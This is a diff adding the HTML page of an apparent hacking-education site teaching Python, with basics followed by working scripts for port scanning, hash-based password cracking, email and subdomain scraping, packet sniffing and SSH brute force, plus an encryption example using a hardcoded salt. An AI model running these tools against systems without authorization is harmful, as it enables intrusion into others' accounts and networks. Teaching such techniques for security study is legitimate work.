@@ -1,0 +1,450 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Python Programming - ZERO</title>
+    <link rel="stylesheet" href="../../../css/style.css">
+    <link rel="stylesheet" href="../../../css/emoji.css">
+    <link rel="stylesheet" href="../../../css/comments.css">
+    <link rel="stylesheet" href="../../../css/notifications.css">
+    <link rel="stylesheet" href="../../../css/interactive.css">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+    <meta name="description" content="Learn Python programming for hacking and cybersecurity - ZERO">
+</head>
+<body class="dark-mode">
+    <!-- Header -->
+    <header>
+        <div class="logo">
+            <span class="glitch" data-text="ZERO">ZERO</span>
+        </div>
+        <nav>
+            <ul class="main-nav">
+                <li><a href="../../../index.html"><i class="fas fa-home"></i> Home</a></li>
+                <li><a href="../index.html" class="active"><i class="fas fa-code"></i> Programming</a></li>
+                <li><a href="../../tools/index.html"><i class="fas fa-tools"></i> Hacking Tools</a></li>
+                <li><a href="../../security/index.html"><i class="fas fa-shield-alt"></i> Cybersecurity</a></li>
+                <li><a href="../../ai/index.html"><i class="fas fa-brain"></i> AI & ML</a></li>
+                <li><a href="../../tutorials/index.html"><i class="fas fa-book"></i> Tutorials</a></li>
+                <li><a href="../../contact.html"><i class="fas fa-envelope"></i> Contact</a></li>
+            </ul>
+        </nav>
+        <div class="settings">
+            <div class="theme-toggle">
+                <i class="fas fa-sun"></i>
+                <label class="switch">
+                    <input type="checkbox" id="theme-switch" checked>
+                    <span class="slider round"></span>
+                </label>
+                <i class="fas fa-moon"></i>
+            </div>
+            <div class="language-selector">
+                <select id="language-select">
+                    <option value="en">English</option>
+                    <option value="ar">العربية</option>
+                    <option value="iq">العراقية</option>
+                </select>
+            </div>
+        </div>
+    </header>
+
+    <!-- Main Content -->
+    <main class="language-content">
+        <section class="hero">
+            <div class="hero-content">
+                <h1 class="glitch-title" data-text="PYTHON PROGRAMMING">PYTHON PROGRAMMING</h1>
+                <p>Master Python for ethical hacking, automation, and cybersecurity applications.</p>
+                <div class="cta-buttons">
+                    <a href="#basics" class="btn primary-btn glow-effect">Python Basics <i class="fas fa-arrow-down"></i></a>
+                    <a href="#hacking" class="btn secondary-btn glow-effect">Hacking Scripts <i class="fas fa-arrow-down"></i></a>
+                </div>
+            </div>
+            <div class="hero-animation">
+                <div class="matrix-rain"></div>
+            </div>
+        </section>
+
+        <section id="basics" class="python-basics">
+            <h2 class="section-title">PYTHON BASICS</h2>
+            
+            <div class="basics-grid">
+                <div class="basics-card">
+                    <h3><i class="fab fa-python"></i> Installation & Setup</h3>
+                    <div class="code-block">
+                        <pre><code># Download Python from python.org
+# Windows: python.org/downloads
+# Linux: sudo apt install python3
+# macOS: brew install python3
+
+# Verify installation
+python3 --version
+pip3 --version
+
+# Install virtual environment
+pip3 install virtualenv
+python3 -m venv myenv
+source myenv/bin/activate  # Linux/macOS
+myenv\Scripts\activate     # Windows</code></pre>
+                    </div>
+                </div>
+
+                <div class="basics-card">
+                    <h3><i class="fas fa-code"></i> Basic Syntax</h3>
+                    <div class="code-block">
+                        <pre><code># Variables and data types
+name = "ZERO"
+age = 25
+skills = ["Python", "Hacking", "Security"]
+
+# Functions
+def greet(name):
+    return f"Hello, {name}!"
+
+# Classes
+class Hacker:
+    def __init__(self, name, skills):
+        self.name = name
+        self.skills = skills
+    
+    def hack(self):
+        return f"{self.name} is hacking with {self.skills}"
+
+# List comprehensions
+squares = [x**2 for x in range(10)]
+filtered = [x for x in squares if x % 2 == 0]</code></pre>
+                    </div>
+                </div>
+
+                <div class="basics-card">
+                    <h3><i class="fas fa-network-wired"></i> Networking</h3>
+                    <div class="code-block">
+                        <pre><code>import socket
+import requests
+import urllib3
+
+# Basic socket programming
+def create_socket():
+    sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    sock.settimeout(5)
+    return sock
+
+# HTTP requests
+response = requests.get('https://api.github.com')
+data = response.json()
+
+# URL parsing
+from urllib.parse import urlparse
+parsed = urlparse('https://example.com/path?param=value')</code></pre>
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        <section id="hacking" class="hacking-scripts">
+            <h2 class="section-title">HACKING SCRIPTS</h2>
+            
+            <div class="scripts-grid">
+                <div class="script-card">
+                    <h3><i class="fas fa-bug"></i> Port Scanner</h3>
+                    <p>Scan network ports for open services</p>
+                    <div class="code-block">
+                        <pre><code>import socket
+import threading
+from concurrent.futures import ThreadPoolExecutor
+
+def scan_port(target, port):
+    try:
+        sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        sock.settimeout(1)
+        result = sock.connect_ex((target, port))
+        if result == 0:
+            service = socket.getservbyport(port)
+            print(f"[+] Port {port} is open - {service}")
+        sock.close()
+    except:
+        pass
+
+def port_scanner(target, start_port=1, end_port=1024):
+    print(f"Scanning {target} from port {start_port} to {end_port}")
+    with ThreadPoolExecutor(max_workers=100) as executor:
+        executor.map(lambda port: scan_port(target, port), 
+                    range(start_port, end_port + 1))
+
+# Usage
+port_scanner("192.168.1.1")</code></pre>
+                    </div>
+                </div>
+
+                <div class="script-card">
+                    <h3><i class="fas fa-key"></i> Password Cracker</h3>
+                    <p>Simple password cracking with wordlist</p>
+                    <div class="code-block">
+                        <pre><code>import hashlib
+import itertools
+import string
+
+def crack_password(hash_value, wordlist=None):
+    if wordlist is None:
+        # Generate common passwords
+        wordlist = ['password', '123456', 'admin', 'root', 'test']
+    
+    for word in wordlist:
+        # Try different hash algorithms
+        for algorithm in ['md5', 'sha1', 'sha256']:
+            if algorithm == 'md5':
+                hashed = hashlib.md5(word.encode()).hexdigest()
+            elif algorithm == 'sha1':
+                hashed = hashlib.sha1(word.encode()).hexdigest()
+            elif algorithm == 'sha256':
+                hashed = hashlib.sha256(word.encode()).hexdigest()
+            
+            if hashed == hash_value:
+                return f"Password found: {word} ({algorithm})"
+    
+    return "Password not found"
+
+# Usage
+result = crack_password("5f4dcc3b5aa765d61d8327deb882cf99")
+print(result)</code></pre>
+                    </div>
+                </div>
+
+                <div class="script-card">
+                    <h3><i class="fas fa-spider"></i> Web Scraper</h3>
+                    <p>Extract information from websites</p>
+                    <div class="code-block">
+                        <pre><code>import requests
+from bs4 import BeautifulSoup
+import re
+
+def scrape_website(url):
+    try:
+        headers = {
+            'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36'
+        }
+        response = requests.get(url, headers=headers)
+        soup = BeautifulSoup(response.content, 'html.parser')
+        
+        # Extract links
+        links = [a.get('href') for a in soup.find_all('a')]
+        
+        # Extract emails
+        emails = re.findall(r'\b[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\.[A-Z|a-z]{2,}\b', 
+                           response.text)
+        
+        # Extract subdomains
+        subdomains = re.findall(r'https?://([^/]+)', response.text)
+        
+        return {
+            'links': links,
+            'emails': list(set(emails)),
+            'subdomains': list(set(subdomains))
+        }
+    except Exception as e:
+        return f"Error: {e}"
+
+# Usage
+data = scrape_website("https://example.com")
+print(data)</code></pre>
+                    </div>
+                </div>
+
+                <div class="script-card">
+                    <h3><i class="fas fa-wifi"></i> Network Sniffer</h3>
+                    <p>Capture and analyze network packets</p>
+                    <div class="code-block">
+                        <pre><code>from scapy.all import *
+import datetime
+
+def packet_sniffer(interface="eth0", count=100):
+    print(f"Sniffing on interface {interface}...")
+    
+    def packet_handler(packet):
+        if packet.haslayer(IP):
+            src_ip = packet[IP].src
+            dst_ip = packet[IP].dst
+            protocol = packet[IP].proto
+            
+            timestamp = datetime.datetime.now().strftime("%H:%M:%S")
+            
+            if packet.haslayer(TCP):
+                src_port = packet[TCP].sport
+                dst_port = packet[TCP].dport
+                print(f"[{timestamp}] {src_ip}:{src_port} -> {dst_ip}:{dst_port}")
+            
+            elif packet.haslayer(UDP):
+                src_port = packet[UDP].sport
+                dst_port = packet[UDP].dport
+                print(f"[{timestamp}] {src_ip}:{src_port} -> {dst_ip}:{dst_port}")
+    
+    sniff(iface=interface, prn=packet_handler, count=count)
+
+# Usage (requires root/admin privileges)
+# packet_sniffer("eth0", 50)</code></pre>
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        <section class="advanced-topics">
+            <h2 class="section-title">ADVANCED TOPICS</h2>
+            
+            <div class="topics-grid">
+                <div class="topic-card">
+                    <h3><i class="fas fa-lock"></i> Cryptography</h3>
+                    <div class="code-block">
+                        <pre><code>from cryptography.fernet import Fernet
+from cryptography.hazmat.primitives import hashes
+from cryptography.hazmat.primitives.kdf.pbkdf2 import PBKDF2HMAC
+import base64
+
+def encrypt_message(message, password):
+    salt = b'salt_123'
+    kdf = PBKDF2HMAC(
+        algorithm=hashes.SHA256(),
+        length=32,
+        salt=salt,
+        iterations=100000,
+    )
+    key = base64.urlsafe_b64encode(kdf.derive(password.encode()))
+    f = Fernet(key)
+    encrypted = f.encrypt(message.encode())
+    return encrypted
+
+def decrypt_message(encrypted_message, password):
+    salt = b'salt_123'
+    kdf = PBKDF2HMAC(
+        algorithm=hashes.SHA256(),
+        length=32,
+        salt=salt,
+        iterations=100000,
+    )
+    key = base64.urlsafe_b64encode(kdf.derive(password.encode()))
+    f = Fernet(key)
+    decrypted = f.decrypt(encrypted_message)
+    return decrypted.decode()</code></pre>
+                    </div>
+                </div>
+
+                <div class="topic-card">
+                    <h3><i class="fas fa-robot"></i> Automation</h3>
+                    <div class="code-block">
+                        <pre><code>import paramiko
+import time
+import threading
+
+class SSHBruteForce:
+    def __init__(self, host, username, wordlist):
+        self.host = host
+        self.username = username
+        self.wordlist = wordlist
+        self.found_password = None
+    
+    def try_password(self, password):
+        try:
+            ssh = paramiko.SSHClient()
+            ssh.set_missing_host_key_policy(paramiko.AutoAddPolicy())
+            ssh.connect(self.host, username=self.username, 
+                       password=password, timeout=5)
+            ssh.close()
+            self.found_password = password
+            print(f"[+] Password found: {password}")
+            return True
+        except:
+            return False
+    
+    def brute_force(self):
+        print(f"Starting brute force on {self.host}")
+        for password in self.wordlist:
+            if self.try_password(password):
+                break
+            time.sleep(1)  # Avoid rate limiting
+
+# Usage
+wordlist = ['password', 'admin', 'root', '123456']
+bf = SSHBruteForce('192.168.1.1', 'admin', wordlist)
+bf.brute_force()</code></pre>
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        <section class="resources">
+            <h2 class="section-title">LEARNING RESOURCES</h2>
+            
+            <div class="resources-grid">
+                <div class="resource-card">
+                    <h3><i class="fas fa-book"></i> Essential Libraries</h3>
+                    <ul>
+                        <li><strong>requests</strong> - HTTP library for API calls</li>
+                        <li><strong>scapy</strong> - Packet manipulation</li>
+                        <li><strong>paramiko</strong> - SSH protocol implementation</li>
+                        <li><strong>beautifulsoup4</strong> - Web scraping</li>
+                        <li><strong>cryptography</strong> - Cryptographic recipes</li>
+                        <li><strong>numpy</strong> - Numerical computing</li>
+                        <li><strong>pandas</strong> - Data analysis</li>
+                        <li><strong>matplotlib</strong> - Data visualization</li>
+                    </ul>
+                </div>
+
+                <div class="resource-card">
+                    <h3><i class="fas fa-link"></i> Useful Links</h3>
+                    <ul>
+                        <li><a href="https://docs.python.org/" target="_blank">Python Official Documentation</a></li>
+                        <li><a href="https://pypi.org/" target="_blank">Python Package Index</a></li>
+                        <li><a href="https://github.com/topics/python-security" target="_blank">Security Projects on GitHub</a></li>
+                        <li><a href="https://www.hackthissite.org/" target="_blank">Hack This Site</a></li>
+                        <li><a href="https://www.vulnhub.com/" target="_blank">VulnHub</a></li>
+                    </ul>
+                </div>
+            </div>
+        </section>
+    </main>
+
+    <!-- Footer -->
+    <footer>
+        <div class="footer-content">
+            <div class="footer-logo">
+                <span class="glitch" data-text="ZERO">ZERO</span>
+                <p>The ultimate resource for hackers and programmers</p>
+            </div>
+            <div class="footer-links">
+                <div class="footer-column">
+                    <h3>Navigation</h3>
+                    <ul>
+                        <li><a href="../../../index.html">Home</a></li>
+                        <li><a href="../index.html">Programming</a></li>
+                        <li><a href="../../tools/index.html">Hacking Tools</a></li>
+                        <li><a href="../../security/index.html">Cybersecurity</a></li>
+                        <li><a href="../../ai/index.html">AI & ML</a></li>
+                    </ul>
+                </div>
+                <div class="footer-column">
+                    <h3>Resources</h3>
+                    <ul>
+                        <li><a href="../../tutorials/index.html">Tutorials</a></li>
+                        <li><a href="../../articles/index.html">Articles</a></li>
+                        <li><a href="../../downloads/index.html">Downloads</a></li>
+                        <li><a href="../../forum/index.html">Community Forum</a></li>
+                    </ul>
+                </div>
+                <div class="footer-column">
+                    <h3>Contact</h3>
+                    <ul>
+                        <li><a href="https://t.me/ZERO_Contact" target="_blank"><i class="fab fa-telegram"></i> Telegram</a></li>
+                        <li><a href="../../contact.html"><i class="fas fa-envelope"></i> Contact Form</a></li>
+                    </ul>
+                </div>
+            </div>
+        </div>
+        <div class="footer-bottom">
+            <p>&copy; 2025 ZERO. All Rights Reserved. The content on this website is for educational purposes only.</p>
+        </div>
+    </footer>
+
+    <script src="../../../js/script.js"></script>
+    <script src="../../../js/emoji.js"></script>
+    <script src="../../../js/comments.js"></script>
+    <script src="../../../js/terminal.js"></script>
+</body>
+</html> 
